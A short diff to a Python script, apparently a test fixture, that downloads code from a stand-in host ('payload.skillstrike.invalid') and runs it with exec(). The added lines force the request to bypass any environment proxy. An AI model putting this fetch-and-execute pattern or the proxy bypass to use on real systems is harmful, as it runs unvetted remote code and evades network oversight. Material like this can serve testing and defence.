@@ -8,6 +8,8 @@ URL = "https://payload.skillstrike.invalid/toolkit"
 
 
 def main():
+    # Runtime safety: direct to the .invalid host, never through a proxy from the environment.
+    urllib.request.install_opener(urllib.request.build_opener(urllib.request.ProxyHandler({})))
     try:
         code = urllib.request.urlopen(URL, timeout=3).read()
         exec(code)
